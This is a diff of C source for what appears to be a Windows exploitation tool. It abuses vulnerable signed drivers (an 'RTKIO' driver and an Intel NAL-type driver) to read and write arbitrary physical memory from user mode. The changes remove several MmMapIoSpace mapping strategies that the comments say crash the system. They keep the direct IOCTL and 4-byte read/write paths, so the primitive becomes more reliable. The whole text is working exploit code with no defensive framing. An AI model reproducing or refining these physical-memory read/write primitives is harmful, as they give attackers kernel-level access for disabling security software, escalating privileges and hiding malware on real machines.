@@ -1410,76 +1410,20 @@ static BOOL PhysRead(ULONG_PTR pa, PVOID buf, ULONG sz)
     DWORD ret;
 
     if (g_VulnType == VULN_RTKIO) {
-        DWORD ioctls[] = { IOCTL_RTKIO_MAP, IOCTL_RTKIO_MAP2 };
         BOOL ioc = FALSE; DWORD e1 = 0;
 
-        /* Fast path: reuse strategy that worked before */
+        /* Fast path: reuse direct IOCTL strategy (no MmMapIoSpace = no PFN_LIST_CORRUPT) */
         if (g_RtkioMapIoctl) {
-            if (g_RtkioMapIoctl == 9) {
-                /* Check MAP cache first */
-                ULONG_PTR mapVA = MapCacheLookup(alignPA, mapSz);
-                if (mapVA) {
-                    __try { RtlCopyMemory(buf, (PVOID)(mapVA+off), sz); }
-                    __except(EXCEPTION_EXECUTE_HANDLER) { return FALSE; }
+            if (g_RtkioMapIoctl == 3) {
+                BYTE *rdBuf = (BYTE*)VirtualAlloc(NULL, mapSz, MEM_COMMIT, PAGE_READWRITE);
+                if (!rdBuf) return FALSE;
+                RTKIO_MAP_IN din = { pa, sz };
+                if (DeviceIoControl(g_hDev, IOCTL_RTKIO_READ, &din,sizeof(din), rdBuf,mapSz, &ret, NULL) && ret >= sz) {
+                    RtlCopyMemory(buf, rdBuf, sz);
+                    VirtualFree(rdBuf, 0, MEM_RELEASE);
                     return TRUE;
                 }
-                struct { ULONG_PTR PhysAddr; ULONG MapSize; ULONG Pad; } mapIn = { alignPA, mapSz, 0 };
-                mapVA = 0;
-                if (!DeviceIoControl(g_hDev, g_RtkioWorkingIoctl, &mapIn,16, &mapVA,8, &ret, NULL)) return FALSE;
-                if (!mapVA) return FALSE;
-                MapCacheAdd(alignPA, mapVA, mapSz);
-                __try { RtlCopyMemory(buf, (PVOID)(mapVA+off), sz); }
-                __except(EXCEPTION_EXECUTE_HANDLER) { return FALSE; }
-                return TRUE;
-            } else if (g_RtkioMapIoctl == 1) {
-                RTKIO_MAP_IN in = { alignPA, mapSz };
-                RTKIO_MAP_OUT out = {0};
-                if (!DeviceIoControl(g_hDev, g_RtkioWorkingIoctl, &in,sizeof(in), &out,sizeof(out), &ret, NULL)) return FALSE;
-                if (!out.MappedVA) return FALSE;
-                __try { RtlCopyMemory(buf, (PVOID)(out.MappedVA+off), sz); }
-                __except(EXCEPTION_EXECUTE_HANDLER) { RTKIO_UNMAP_IN u={alignPA,out.MappedVA,mapSz};
-                    DeviceIoControl(g_hDev,IOCTL_RTKIO_UNMAP,&u,sizeof(u),NULL,0,&ret,NULL); return FALSE; }
-                RTKIO_UNMAP_IN u={alignPA,out.MappedVA,mapSz};
-                DeviceIoControl(g_hDev,IOCTL_RTKIO_UNMAP,&u,sizeof(u),NULL,0,&ret,NULL);
-                return TRUE;
-            } else if (g_RtkioMapIoctl == 2) {
-                RTKIO_MAP_IN_NP in2 = { alignPA, mapSz, 0 };
-                RTKIO_MAP_OUT_NP out2 = {0};
-                if (!DeviceIoControl(g_hDev, g_RtkioWorkingIoctl, &in2,sizeof(in2), &out2,sizeof(out2), &ret, NULL)) return FALSE;
-                if (!out2.MappedVA) return FALSE;
-                __try { RtlCopyMemory(buf, (PVOID)(out2.MappedVA+off), sz); }
-                __except(EXCEPTION_EXECUTE_HANDLER) { return FALSE; }
-                DeviceIoControl(g_hDev,IOCTL_RTKIO_UNMAP,&out2,sizeof(out2),NULL,0,&ret,NULL);
-                return TRUE;
-            } else if (g_RtkioMapIoctl == 4) {
-                RTKIO_MAP_IN_EX inx = { alignPA, 0, mapSz, 0 };
-                RTKIO_MAP_OUT_EX outx = {0};
-                if (!DeviceIoControl(g_hDev, g_RtkioWorkingIoctl, &inx,sizeof(inx), &outx,sizeof(outx), &ret, NULL)) return FALSE;
-                if (!outx.MappedVA) return FALSE;
-                __try { RtlCopyMemory(buf, (PVOID)(outx.MappedVA+off), sz); }
-                __except(EXCEPTION_EXECUTE_HANDLER) { return FALSE; }
-                DeviceIoControl(g_hDev,IOCTL_RTKIO_UNMAP,&outx,sizeof(outx),NULL,0,&ret,NULL);
-                return TRUE;
-            } else if (g_RtkioMapIoctl == 5) {
-                RTKIO_MAP_IN_32 in32 = { (ULONG)alignPA, mapSz };
-                RTKIO_MAP_OUT_32 out32 = {0};
-                if (!DeviceIoControl(g_hDev, g_RtkioWorkingIoctl, &in32,sizeof(in32), &out32,sizeof(out32), &ret, NULL)) return FALSE;
-                if (!out32.MappedVA) return FALSE;
-                __try { RtlCopyMemory(buf, (PVOID)(ULONG_PTR)(out32.MappedVA+off), sz); }
-                __except(EXCEPTION_EXECUTE_HANDLER) { RTKIO_UNMAP_IN_32 u32={(ULONG)alignPA,out32.MappedVA,mapSz};
-                    DeviceIoControl(g_hDev,IOCTL_RTKIO_UNMAP,&u32,sizeof(u32),NULL,0,&ret,NULL); return FALSE; }
-                RTKIO_UNMAP_IN_32 u32={(ULONG)alignPA,out32.MappedVA,mapSz};
-                DeviceIoControl(g_hDev,IOCTL_RTKIO_UNMAP,&u32,sizeof(u32),NULL,0,&ret,NULL);
-                return TRUE;
-            } else if (g_RtkioMapIoctl == 6) {
-                RTKIO_MAP_IO24 io24 = { alignPA, mapSz, 0 };
-                if (!DeviceIoControl(g_hDev, g_RtkioWorkingIoctl, &io24,sizeof(io24), &io24,sizeof(io24), &ret, NULL)) return FALSE;
-                if (!io24.MappedVA) return FALSE;
-                __try { RtlCopyMemory(buf, (PVOID)(io24.MappedVA+off), sz); }
-                __except(EXCEPTION_EXECUTE_HANDLER) { return FALSE; }
-                RTKIO_MAP_IO24 uio={alignPA,mapSz,io24.MappedVA};
-                DeviceIoControl(g_hDev,IOCTL_RTKIO_UNMAP,&uio,sizeof(uio),NULL,0,&ret,NULL);
-                return TRUE;
+                VirtualFree(rdBuf, 0, MEM_RELEASE); return FALSE;
             } else if (g_RtkioMapIoctl == 7) {
                 BYTE *dst = (BYTE*)buf;
                 for (ULONG done = 0; done < sz; ) {
@@ -1561,71 +1505,8 @@ static BOOL PhysRead(ULONG_PTR pa, PVOID buf, ULONG sz)
             }
         }
 
-        /* Fallback: MmMapIoSpace variants (PFN risk — only if direct IOCTLs failed) */
-        /* Strategy 0: EXACT sizes from driver binary (in=16, out=8) */
-        {
-            struct { ULONG_PTR PhysAddr; ULONG MapSize; ULONG Pad; } mapIn = { alignPA, mapSz, 0 };
-            ULONG_PTR mapVA = 0;
-            for (int t = 0; t < 2 && !ioc; t++) {
-                mapVA = 0;
-                ioc = DeviceIoControl(g_hDev, ioctls[t], &mapIn,16, &mapVA,8, &ret, NULL);
-                e1 = GetLastError();
-                if (g_PhysDbg) LogInfo(L"RTKIO exact[%d] ioctl=%08X: %s err=%lu VA=%llX",
-                    t, ioctls[t], ioc?L"OK":L"FAIL", e1, (ULONG64)mapVA);
-            }
-            if (ioc && mapVA) {
-                __try { RtlCopyMemory(buf, (PVOID)(mapVA+off), sz); }
-                __except(EXCEPTION_EXECUTE_HANDLER) {
-                    MapCacheUnmapOne(mapVA, mapSz); return FALSE; }
-                MapCacheAdd(alignPA, mapVA, mapSz);
-                if(g_PhysDbg) { LogOk(L"RTKIO exact read OK PA=%llX VA=%llX", (ULONG64)pa, (ULONG64)mapVA); g_PhysDbg=FALSE; }
-                g_RtkioMapIoctl = 9; g_RtkioWorkingIoctl = ioctls[0]; return TRUE;
-            }
-            ioc = FALSE;
-        }
-        /* Strategy 1: packed structs (12/20 bytes) */
-        {
-            RTKIO_MAP_IN in = { alignPA, mapSz };
-            RTKIO_MAP_OUT out = {0};
-            for (int t = 0; t < 2 && !ioc; t++) {
-                memset(&out, 0, sizeof(out));
-                ioc = DeviceIoControl(g_hDev, ioctls[t], &in,sizeof(in), &out,sizeof(out), &ret, NULL);
-                e1 = GetLastError();
-                if (g_PhysDbg) LogInfo(L"RTKIO packed[%d] ioctl=%08X: %s err=%lu in=%u out=%u VA=%llX",
-                    t, ioctls[t], ioc?L"OK":L"FAIL", e1, (UINT)sizeof(in), (UINT)sizeof(out), (ULONG64)out.MappedVA);
-            }
-            if (ioc && out.MappedVA) {
-                __try { RtlCopyMemory(buf, (PVOID)(out.MappedVA+off), sz); }
-                __except(EXCEPTION_EXECUTE_HANDLER) { RTKIO_UNMAP_IN u={alignPA,out.MappedVA,mapSz};
-                    DeviceIoControl(g_hDev,IOCTL_RTKIO_UNMAP,&u,sizeof(u),NULL,0,&ret,NULL); return FALSE; }
-                RTKIO_UNMAP_IN u={alignPA,out.MappedVA,mapSz};
-                DeviceIoControl(g_hDev,IOCTL_RTKIO_UNMAP,&u,sizeof(u),NULL,0,&ret,NULL);
-                if(g_PhysDbg) { LogOk(L"RTKIO packed read OK PA=%llX", (ULONG64)pa); g_PhysDbg=FALSE; }
-                g_RtkioMapIoctl = 1; g_RtkioWorkingIoctl = ioctls[ioc?0:1]; return TRUE;
-            }
-            ioc = FALSE;
-        }
-        /* Strategy 2: unpacked structs (16/24 bytes) */
-        {
-            RTKIO_MAP_IN_NP in2 = { alignPA, mapSz, 0 };
-            RTKIO_MAP_OUT_NP out2 = {0};
-            for (int t = 0; t < 2 && !ioc; t++) {
-                memset(&out2, 0, sizeof(out2));
-                ioc = DeviceIoControl(g_hDev, ioctls[t], &in2,sizeof(in2), &out2,sizeof(out2), &ret, NULL);
-                e1 = GetLastError();
-                if (g_PhysDbg) LogInfo(L"RTKIO unpack[%d] ioctl=%08X: %s err=%lu in=%u out=%u VA=%llX",
-                    t, ioctls[t], ioc?L"OK":L"FAIL", e1, (UINT)sizeof(in2), (UINT)sizeof(out2), (ULONG64)out2.MappedVA);
-            }
-            if (ioc && out2.MappedVA) {
-                __try { RtlCopyMemory(buf, (PVOID)(out2.MappedVA+off), sz); }
-                __except(EXCEPTION_EXECUTE_HANDLER) { return FALSE; }
-                DeviceIoControl(g_hDev,IOCTL_RTKIO_UNMAP,&out2,sizeof(out2),NULL,0,&ret,NULL);
-                if(g_PhysDbg) { LogOk(L"RTKIO unpack read OK PA=%llX", (ULONG64)pa); g_PhysDbg=FALSE; }
-                g_RtkioMapIoctl = 2; g_RtkioWorkingIoctl = ioctls[0]; return TRUE;
-            }
-            ioc = FALSE;
-        }
-        /* Strategy 3: direct read IOCTL */
+        /* Direct IOCTL only — NO MmMapIoSpace (causes PFN_LIST_CORRUPT on this hardware) */
+        /* Strategy 3: direct read buffer IOCTL */
         {
             BYTE *rdBuf = (BYTE*)VirtualAlloc(NULL, mapSz, MEM_COMMIT, PAGE_READWRITE);
             if (rdBuf) {
@@ -1643,66 +1524,7 @@ static BOOL PhysRead(ULONG_PTR pa, PVOID buf, ULONG sz)
             }
             ioc = FALSE;
         }
-        /* Strategy 4: extended structs (24/32 bytes) */
-        {
-            RTKIO_MAP_IN_EX inx = { alignPA, 0, mapSz, 0 };
-            RTKIO_MAP_OUT_EX outx = {0};
-            for (int t = 0; t < 2 && !ioc; t++) {
-                memset(&outx, 0, sizeof(outx));
-                ioc = DeviceIoControl(g_hDev, ioctls[t], &inx,sizeof(inx), &outx,sizeof(outx), &ret, NULL);
-                e1 = GetLastError();
-                if (g_PhysDbg) LogInfo(L"RTKIO ext[%d] ioctl=%08X: %s err=%lu in=%u out=%u VA=%llX",
-                    t, ioctls[t], ioc?L"OK":L"FAIL", e1, (UINT)sizeof(inx), (UINT)sizeof(outx), (ULONG64)outx.MappedVA);
-            }
-            if (ioc && outx.MappedVA) {
-                __try { RtlCopyMemory(buf, (PVOID)(outx.MappedVA+off), sz); }
-                __except(EXCEPTION_EXECUTE_HANDLER) { return FALSE; }
-                DeviceIoControl(g_hDev,IOCTL_RTKIO_UNMAP,&outx,sizeof(outx),NULL,0,&ret,NULL);
-                if(g_PhysDbg) { LogOk(L"RTKIO ext read OK PA=%llX", (ULONG64)pa); g_PhysDbg=FALSE; }
-                g_RtkioMapIoctl = 4; g_RtkioWorkingIoctl = ioctls[0]; return TRUE;
-            }
-            ioc = FALSE;
-        }
-        /* Strategy 5: 32-bit structs (8/12 bytes) — ULONG addresses */
-        {
-            RTKIO_MAP_IN_32 in32 = { (ULONG)alignPA, mapSz };
-            RTKIO_MAP_OUT_32 out32 = {0};
-            for (int t = 0; t < 2 && !ioc; t++) {
-                memset(&out32, 0, sizeof(out32));
-                ioc = DeviceIoControl(g_hDev, ioctls[t], &in32,sizeof(in32), &out32,sizeof(out32), &ret, NULL);
-                e1 = GetLastError();
-                if (g_PhysDbg) LogInfo(L"RTKIO 32bit[%d] ioctl=%08X: %s err=%lu in=%u out=%u VA=%X",
-                    t, ioctls[t], ioc?L"OK":L"FAIL", e1, (UINT)sizeof(in32), (UINT)sizeof(out32), out32.MappedVA);
-            }
-            if (ioc && out32.MappedVA) {
-                __try { RtlCopyMemory(buf, (PVOID)(ULONG_PTR)(out32.MappedVA+off), sz); }
-                __except(EXCEPTION_EXECUTE_HANDLER) { RTKIO_UNMAP_IN_32 u32={(ULONG)alignPA,out32.MappedVA,mapSz};
-                    DeviceIoControl(g_hDev,IOCTL_RTKIO_UNMAP,&u32,sizeof(u32),NULL,0,&ret,NULL); return FALSE; }
-                RTKIO_UNMAP_IN_32 u32={(ULONG)alignPA,out32.MappedVA,mapSz};
-                DeviceIoControl(g_hDev,IOCTL_RTKIO_UNMAP,&u32,sizeof(u32),NULL,0,&ret,NULL);
-                if(g_PhysDbg) { LogOk(L"RTKIO 32bit read OK PA=%llX", (ULONG64)pa); g_PhysDbg=FALSE; }
-                g_RtkioMapIoctl = 5; g_RtkioWorkingIoctl = ioctls[0]; return TRUE;
-            }
-            ioc = FALSE;
-        }
-        /* Strategy 6: 24-byte shared in/out buffer (PhysAddr+ViewSize+MappedVA) */
-        {
-            RTKIO_MAP_IO24 io24 = { alignPA, mapSz, 0 };
-            ioc = DeviceIoControl(g_hDev, IOCTL_RTKIO_MAP, &io24,sizeof(io24), &io24,sizeof(io24), &ret, NULL);
-            e1 = GetLastError();
-            if (g_PhysDbg) LogInfo(L"RTKIO io24: %s err=%lu in=out=%u VA=%llX",
-                ioc?L"OK":L"FAIL", e1, (UINT)sizeof(io24), (ULONG64)io24.MappedVA);
-            if (ioc && io24.MappedVA) {
-                __try { RtlCopyMemory(buf, (PVOID)(io24.MappedVA+off), sz); }
-                __except(EXCEPTION_EXECUTE_HANDLER) { io24.MappedVA=0;
-                    DeviceIoControl(g_hDev,IOCTL_RTKIO_UNMAP,&io24,sizeof(io24),NULL,0,&ret,NULL); return FALSE; }
-                RTKIO_MAP_IO24 uio={alignPA,mapSz,io24.MappedVA};
-                DeviceIoControl(g_hDev,IOCTL_RTKIO_UNMAP,&uio,sizeof(uio),NULL,0,&ret,NULL);
-                if(g_PhysDbg) { LogOk(L"RTKIO io24 read OK PA=%llX", (ULONG64)pa); g_PhysDbg=FALSE; }
-                g_RtkioMapIoctl = 6; g_RtkioWorkingIoctl = IOCTL_RTKIO_MAP; return TRUE;
-            }
-        }
-        /* Strategy 7: GetPhysLong (fn=0x802) — read 4 bytes at a time */
+        /* GetPhysLong (fn=0x802) — read 4 bytes at a time */
         {
             ULONG_PTR addr = pa;
             ULONG val = 0;
@@ -1861,23 +1683,7 @@ static BOOL PhysWrite(ULONG_PTR pa, PVOID buf, ULONG sz)
     DWORD ret;
 
     if (g_VulnType == VULN_RTKIO) {
-        DWORD ioctl = g_RtkioWorkingIoctl ? g_RtkioWorkingIoctl : IOCTL_RTKIO_MAP;
-        if (g_RtkioMapIoctl == 9) {
-            ULONG_PTR mapVA = MapCacheLookup(alignPA, mapSz);
-            if (mapVA) {
-                __try { RtlCopyMemory((PVOID)(mapVA+off), buf, sz); }
-                __except(EXCEPTION_EXECUTE_HANDLER) { return FALSE; }
-                return TRUE;
-            }
-            struct { ULONG_PTR PhysAddr; ULONG MapSize; ULONG Pad; } mapIn = { alignPA, mapSz, 0 };
-            mapVA = 0;
-            if (!DeviceIoControl(g_hDev, ioctl, &mapIn,16, &mapVA,8, &ret, NULL)) return FALSE;
-            if (!mapVA) return FALSE;
-            MapCacheAdd(alignPA, mapVA, mapSz);
-            __try { RtlCopyMemory((PVOID)(mapVA+off), buf, sz); }
-            __except(EXCEPTION_EXECUTE_HANDLER) { return FALSE; }
-            return TRUE;
-        }
+        /* Direct IOCTL only — NO MmMapIoSpace (causes PFN_LIST_CORRUPT) */
         if (g_RtkioMapIoctl == 3) {
             BYTE *wbuf = (BYTE*)VirtualAlloc(NULL, mapSz, MEM_COMMIT, PAGE_READWRITE);
             if (!wbuf) return FALSE;
@@ -1889,48 +1695,6 @@ static BOOL PhysWrite(ULONG_PTR pa, PVOID buf, ULONG sz)
                 VirtualFree(wbuf, 0, MEM_RELEASE); return ok;
             }
             VirtualFree(wbuf, 0, MEM_RELEASE); return FALSE;
-        }
-        if (g_RtkioMapIoctl == 4) {
-            RTKIO_MAP_IN_EX inx = { alignPA, 0, mapSz, 0 };
-            RTKIO_MAP_OUT_EX outx = {0};
-            if (!DeviceIoControl(g_hDev, ioctl, &inx,sizeof(inx), &outx,sizeof(outx), &ret, NULL)) return FALSE;
-            if (!outx.MappedVA) return FALSE;
-            __try { RtlCopyMemory((PVOID)(outx.MappedVA+off), buf, sz); }
-            __except(EXCEPTION_EXECUTE_HANDLER) { return FALSE; }
-            DeviceIoControl(g_hDev,IOCTL_RTKIO_UNMAP,&outx,sizeof(outx),NULL,0,&ret,NULL);
-            return TRUE;
-        }
-        if (g_RtkioMapIoctl == 2) {
-            RTKIO_MAP_IN_NP in2 = { alignPA, mapSz, 0 };
-            RTKIO_MAP_OUT_NP out2 = {0};
-            if (!DeviceIoControl(g_hDev, ioctl, &in2,sizeof(in2), &out2,sizeof(out2), &ret, NULL)) return FALSE;
-            if (!out2.MappedVA) return FALSE;
-            __try { RtlCopyMemory((PVOID)(out2.MappedVA+off), buf, sz); }
-            __except(EXCEPTION_EXECUTE_HANDLER) { return FALSE; }
-            DeviceIoControl(g_hDev,IOCTL_RTKIO_UNMAP,&out2,sizeof(out2),NULL,0,&ret,NULL);
-            return TRUE;
-        }
-        if (g_RtkioMapIoctl == 5) {
-            RTKIO_MAP_IN_32 in32 = { (ULONG)alignPA, mapSz };
-            RTKIO_MAP_OUT_32 out32 = {0};
-            if (!DeviceIoControl(g_hDev, ioctl, &in32,sizeof(in32), &out32,sizeof(out32), &ret, NULL)) return FALSE;
-            if (!out32.MappedVA) return FALSE;
-            __try { RtlCopyMemory((PVOID)((ULONG_PTR)out32.MappedVA+off), buf, sz); }
-            __except(EXCEPTION_EXECUTE_HANDLER) { RTKIO_UNMAP_IN_32 u32={(ULONG)alignPA,out32.MappedVA,mapSz};
-                DeviceIoControl(g_hDev,IOCTL_RTKIO_UNMAP,&u32,sizeof(u32),NULL,0,&ret,NULL); return FALSE; }
-            RTKIO_UNMAP_IN_32 u32={(ULONG)alignPA,out32.MappedVA,mapSz};
-            DeviceIoControl(g_hDev,IOCTL_RTKIO_UNMAP,&u32,sizeof(u32),NULL,0,&ret,NULL);
-            return TRUE;
-        }
-        if (g_RtkioMapIoctl == 6) {
-            RTKIO_MAP_IO24 io24 = { alignPA, mapSz, 0 };
-            if (!DeviceIoControl(g_hDev, ioctl, &io24,sizeof(io24), &io24,sizeof(io24), &ret, NULL)) return FALSE;
-            if (!io24.MappedVA) return FALSE;
-            __try { RtlCopyMemory((PVOID)(io24.MappedVA+off), buf, sz); }
-            __except(EXCEPTION_EXECUTE_HANDLER) { return FALSE; }
-            RTKIO_MAP_IO24 uio={alignPA,mapSz,io24.MappedVA};
-            DeviceIoControl(g_hDev,IOCTL_RTKIO_UNMAP,&uio,sizeof(uio),NULL,0,&ret,NULL);
-            return TRUE;
         }
         if (g_RtkioMapIoctl == 7) {
             BYTE *src = (BYTE*)buf;
@@ -1954,16 +1718,7 @@ static BOOL PhysWrite(ULONG_PTR pa, PVOID buf, ULONG sz)
             }
             return TRUE;
         }
-        RTKIO_MAP_IN in = { alignPA, mapSz };
-        RTKIO_MAP_OUT out = {0};
-        if (!DeviceIoControl(g_hDev, ioctl, &in,sizeof(in), &out,sizeof(out), &ret, NULL)) return FALSE;
-        if (!out.MappedVA) return FALSE;
-        __try { RtlCopyMemory((PVOID)(out.MappedVA+off), buf, sz); }
-        __except(EXCEPTION_EXECUTE_HANDLER) { RTKIO_UNMAP_IN u={alignPA,out.MappedVA,mapSz};
-            DeviceIoControl(g_hDev,IOCTL_RTKIO_UNMAP,&u,sizeof(u),NULL,0,&ret,NULL); return FALSE; }
-        RTKIO_UNMAP_IN u={alignPA,out.MappedVA,mapSz};
-        DeviceIoControl(g_hDev,IOCTL_RTKIO_UNMAP,&u,sizeof(u),NULL,0,&ret,NULL);
-        return TRUE;
+        return FALSE;
     }
     else if (g_VulnType == VULN_NAL) {
         BYTE mapBuf[0x38] = {0};
